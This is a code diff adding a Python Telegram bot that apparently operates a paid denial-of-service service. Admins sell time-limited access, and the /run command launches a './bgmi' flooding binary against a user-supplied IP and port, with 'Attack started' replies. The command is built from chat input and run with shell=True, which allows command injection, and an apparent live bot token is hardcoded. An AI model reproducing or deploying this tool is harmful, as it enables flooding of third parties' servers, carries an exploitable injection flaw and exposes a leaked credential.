@@ -1,0 +1,116 @@
+import telebot
+import json
+import logging
+import time
+import subprocess
+
+# Configure logging
+logging.basicConfig(level=logging.INFO)
+
+# Bot token from @BotFather (Keep it secure)
+API_TOKEN = '8625219395:AAHUVXmHpfAALW1x7FN4udzUqTNY9OwoRtc'
+
+# Administrator IDs
+ADMIN_IDS = {7396297758}
+
+# Initialize the bot
+bot = telebot.TeleBot(API_TOKEN)
+
+# Load or initialize authorized users
+def load_users():
+    try:
+        with open('authorized_users.json', 'r') as f:
+            return json.load(f)
+    except (FileNotFoundError, json.JSONDecodeError):
+        return {}
+
+AUTHORIZED_USERS = load_users()
+
+def save_users():
+    with open('authorized_users.json', 'w') as f:
+        json.dump(AUTHORIZED_USERS, f)
+
+def is_admin(user_id):
+    return int(user_id) in ADMIN_IDS
+
+@bot.message_handler(commands=['start'])
+def send_welcome(message):
+    user_id = str(message.from_user.id)
+    if is_admin(user_id):
+        bot.reply_to(message, "Welcome, admin! Use /add, /remove, /list, /run to manage users and commands.")
+    elif user_id in AUTHORIZED_USERS and time.time() < AUTHORIZED_USERS[user_id]:
+        bot.reply_to(message, "Welcome back! You are authorized to use this bot.")
+    else:
+        bot.reply_to(message, "You are not authorized to use this bot. Please contact the administrator.")
+
+@bot.message_handler(commands=['add'])
+def add_user(message):
+    if not is_admin(message.from_user.id):
+        bot.reply_to(message, "You are not authorized to use this command.")
+        return
+
+    parts = message.text.split()[1:]
+    if len(parts) != 2:
+        bot.reply_to(message, "Usage: /add user_id duration_in_seconds")
+        return
+
+    user_id, duration = parts
+    duration_seconds = int(duration)
+    expiry_time = time.time() + duration_seconds
+    AUTHORIZED_USERS[user_id] = expiry_time
+    save_users()
+    bot.reply_to(message, f"User {user_id} added with duration {duration_seconds} seconds.")
+
+@bot.message_handler(commands=['remove'])
+def remove_user(message):
+    if not is_admin(message.from_user.id):
+        bot.reply_to(message, "You are not authorized to use this command.")
+        return
+
+    user_id = message.text.split()[1]
+    if user_id in AUTHORIZED_USERS:
+        del AUTHORIZED_USERS[user_id]
+        save_users()
+        bot.reply_to(message, f"User {user_id} removed.")
+    else:
+        bot.reply_to(message, "User not found.")
+
+@bot.message_handler(commands=['list'])
+def list_users(message):
+    if not is_admin(message.from_user.id):
+        bot.reply_to(message, "You are not authorized to use this command.")
+        return
+
+    if not AUTHORIZED_USERS:
+        bot.reply_to(message, "No authorized users.")
+        return
+
+    response = "Authorized Users:\n"
+    for user_id, expiry in AUTHORIZED_USERS.items():
+        response += f"User: {user_id}, Expires: {time.ctime(expiry)}\n"
+    bot.reply_to(message, response)
+
+@bot.message_handler(commands=['run'])
+def run_command(message):
+    if not is_admin(message.from_user.id):
+        bot.reply_to(message, "You are not authorized to use this command.")
+        return
+
+    args = message.text.split()[1:]
+    if len(args) != 4:
+        bot.reply_to(message, "Usage: /run <IP> <port> <time> <threads>")
+        return
+
+    ip, port, time_seconds, threads = args
+    command = f"./bgmi {ip} {port} {time_seconds} {threads}"
+    bot.reply_to(message, f"🚀Attack started on IP: {ip} Port: {port} Time: {time_seconds} seconds.")
+    try:
+        process = subprocess.run(command, shell=True, capture_output=True, text=True)
+        response = f"Attack on {ip}:{port} completed 🚀\nOutput:\n{process.stdout}\nErrors:\n{process.stderr}"
+        bot.reply_to(message, response)
+    except Exception as e:
+        bot.reply_to(message, f"Error executing command: {e}")
+
+# Start polling
+if __name__ == '__main__':
+    bot.polling(none_stop=True)
